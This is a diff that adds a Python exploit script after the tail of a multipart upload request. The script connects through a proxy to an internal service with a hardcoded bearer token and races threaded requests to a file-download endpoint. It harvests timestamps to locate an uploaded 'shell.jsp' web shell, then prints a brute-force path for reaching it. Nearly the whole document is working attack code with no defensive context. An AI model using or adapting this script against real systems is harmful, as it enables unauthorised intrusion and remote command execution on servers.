@@ -42,3 +42,81 @@ Content-Type: application/octet-stream
 
 original content
 ------WebKitFormBoundary7MA4YWxk--
+
+
+
+import socket, threading, re
+
+PROXY = ("10.255.249.230", 8888)
+TARGET_HOST = "10.30.132.82"
+TARGET_PORT = 8081
+TOKEN = "eyJhbGci...nTwhxQ0sXLgKFDTG0bOJWHQ"
+FILEPATH = "470544/1798527414820_ef8b7995-aa79-40f2-895d-36fb77b59cff.jsp"
+
+def connect_via_proxy():
+    s = socket.socket()
+    s.connect(PROXY)
+    # HTTP CONNECT tunnel
+    s.send(f"CONNECT {TARGET_HOST}:{TARGET_PORT} HTTP/1.1\r\nHost: {TARGET_HOST}:{TARGET_PORT}\r\n\r\n".encode())
+    resp = s.recv(4096)
+    if b"200" not in resp:
+        raise Exception(f"Proxy CONNECT failed: {resp}")
+    return s
+
+def make_request(filename):
+    body = 'data={"fileName":"' + filename + '","filePath":"' + FILEPATH + '","storage":"storage_4_tmp","type":"5"}&isSecurity=0'
+    req = (
+        f"POST /ServiceMobile_V02/resources/file/downloadTmpFile HTTP/1.1\r\n"
+        f"Host: {TARGET_HOST}:{TARGET_PORT}\r\n"
+        f"Authorization: Bearer {TOKEN}\r\n"
+        f"Content-Type: application/x-www-form-urlencoded\r\n"
+        f"Content-Length: {len(body)}\r\n"
+        f"\r\n"
+        f"{body}"
+    )
+    return req.encode()
+
+results = {}
+barrier = threading.Barrier(3)
+
+def send_probe(name, order):
+    s = connect_via_proxy()
+    req = make_request("/shell.jsp")
+    barrier.wait()
+    if order == 3:
+        import time; time.sleep(0.001)
+    s.send(req)
+    resp = s.recv(4096).decode(errors='ignore')
+    s.close()
+    results[name] = resp
+
+def send_drop(name):
+    s = connect_via_proxy()
+    req = make_request("shell.jsp")
+    barrier.wait()
+    import time; time.sleep(0.0005)
+    s.send(req)
+    s.close()
+    results[name] = "DROPPED"
+
+t1 = threading.Thread(target=send_probe, args=("before", 1))
+t2 = threading.Thread(target=send_drop,  args=("real",))
+t3 = threading.Thread(target=send_probe, args=("after", 3))
+
+t1.start(); t2.start(); t3.start()
+t1.join();  t2.join();  t3.join()
+
+print("=== Before ===")
+print(results["before"][:500])
+print("\n=== Real ===")
+print(results["real"])
+print("\n=== After ===")
+print(results["after"][:500])
+
+timestamps = re.findall(r'(\d{13})', results.get("before","") + results.get("after",""))
+if len(timestamps) >= 2:
+    t_min = min(int(t) for t in timestamps)
+    t_max = max(int(t) for t in timestamps)
+    print(f"\n[*] File = {{T}}shell.jsp, T trong [{t_min}, {t_max}]")
+    print(f"[*] Range: {t_max - t_min} ms")
+    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}shell.jsp")
